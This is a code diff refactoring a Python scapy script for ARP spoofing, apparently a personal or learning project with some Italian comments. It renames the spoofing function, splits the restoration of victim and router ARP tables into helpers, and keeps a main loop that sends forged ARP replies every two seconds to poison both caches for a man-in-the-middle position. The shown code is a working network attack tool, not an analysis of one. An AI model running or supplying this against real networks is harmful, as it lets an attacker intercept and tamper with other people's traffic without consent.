@@ -17,7 +17,7 @@ from scapy.all import ARP, send
 import time
 
 # Function to send ARP spoofing packets to the victim
-def vittima_spoof(victim_ip, victim_mac, fake_mac, fake_ip):
+def victim_spoof(victim_ip, victim_mac, fake_mac, fake_ip):
     # Create a forged ARP reply packet
     arp_reply = ARP()
     arp_reply.op = 2  # Operation type 2 means 'ARP reply' (is-at)
@@ -41,61 +41,35 @@ def router_spoof(router_ip, router_mac, fake_mac, fake_ip):
     send(arp_reply, verbose=False)
 
 
+def victim_restore(victim_ip, victim_mac, router_ip, router_mac):
+    # Create another ARP reply to inform the victim of the correct router MAC
+    arp_response = ARP()
+    arp_response.op = 2
+    arp_response.pdst = victim_ip # Victim's IP address
+    arp_response.hwdst = victim_mac # Victim's MAC address
+    arp_response.hwsrc = router_mac # Router's MAC address
+    arp_response.psrc = router_ip # Router's IP address
+    send(arp_response)
+
+    
+def router_restore(victim_ip, victim_mac, router_ip, router_mac):
+    # We create an ARP packet to send the correct mapping to the router's ARP cache
+    arp_response = ARP()
+    arp_response.op = 2
+    arp_response.pdst = router_ip  # Router's IP address
+    arp_response.hwdst = router_mac # Router's MAC address
+    arp_response.hwsrc = victim_mac # Victim's MAC address
+    arp_response.psrc = victim_ip  # Victim's IP address
+    send(arp_response)
+
 
 def leaving_quietly(victim_ip, victim_mac, router_ip, router_mac):
     # --- Restore the router's ARP table ---
-    # We create an ARP packet to send the correct mapping to the router's ARP cache
-    arp_response = ARP()
-
-    # Set ARP operation type: 2 means 'ARP reply'
-    arp_response.op = 2
-
-    # Set the IP address of the router as the target
-    arp_response.pdst = router_ip  # Router's IP address
-
-    # Set the MAC address of the router as the target hardware address
-    arp_response.hwdst = router_mac # Router's MAC address
-
-    # Set the real MAC address of the victim (so the router learns the correct binding)
-    arp_response.hwsrc = victim_mac # Victim's MAC address
-
-    # Set the victim's IP address as the source IP
-    arp_response.psrc = victim_ip  # Victim's IP address
-
-    # Send the ARP packet to the router to fix its ARP table
-    send(arp_response)
+    router_restore(victim_ip, victim_mac, router_ip, router_mac)
 
     # --- Restore the victim's ARP table (typically Windows) ---
-    # Create another ARP reply to inform the victim of the correct router MAC
-    arp_response = ARP()
+    victim_restore(victim_ip, victim_mac, router_ip, router_mac)
 
-    # Again, set operation type to ARP reply
-    arp_response.op = 2
-
-    # Set the victim's IP address as the destination
-    arp_response.pdst = victim_ip # Victim's IP address
-
-    # Set the victim's MAC address as the destination hardware
-    arp_response.hwdst = victim_mac # Victim's MAC address
-
-    # Set the real MAC address of the router (to reestablish trust)
-    arp_response.hwsrc = router_mac # Router's MAC address
-
-    # Set the router's IP address as the source IP
-    arp_response.psrc = router_ip # Router's IP address
-
-    # Send the ARP packet to the victim to fix its ARP table
-    send(arp_response)
-
-# If the script is interrupted manually (e.g., with Ctrl+C), handle it gracefully
-try:
-    # Simulate the main program execution (e.g., ARP spoofing or MITM logic)
-    while True:
-        # This is where the attack logic would go (e.g., sending spoof packets)
-        pass  # Placeholder for the active attack code
-except KeyboardInterrupt as err:
-    # When a keyboard interrupt occurs, restore the ARP tables
-    print("Exiting... ARP tables have been restored.")
 
 
 
@@ -114,7 +88,7 @@ if __name__ == "__main__":
         # Infinite loop to continuously send ARP spoof packets
         while True:
             # Spoof the victim to believe the attacker is the router
-            vittima_spoof(victim_ip, victim_mac, attacker_mac, router_ip)
+            victim_spoof(victim_ip, victim_mac, attacker_mac, router_ip)
             # Spoof the router to believe the attacker is the victim
             router_spoof(router_ip, router_mac, attacker_mac, victim_ip)
             # Wait for 2 seconds before sending the next set of spoofed packetsrep
@@ -122,11 +96,11 @@ if __name__ == "__main__":
     except KeyboardInterrupt:
         # Graceful exit when the user presses Ctrl+C
         leaving_quietly(victim_ip, victim_mac, router_ip, router_mac)
-        print("Exiting the script")
+        print("Exiting... ARP tables have been restored.")
 
 
 
-# lato vittima
+# lato victim
 # arp -a (router e attaccante dovrebbero avere stesso mac)
 
 
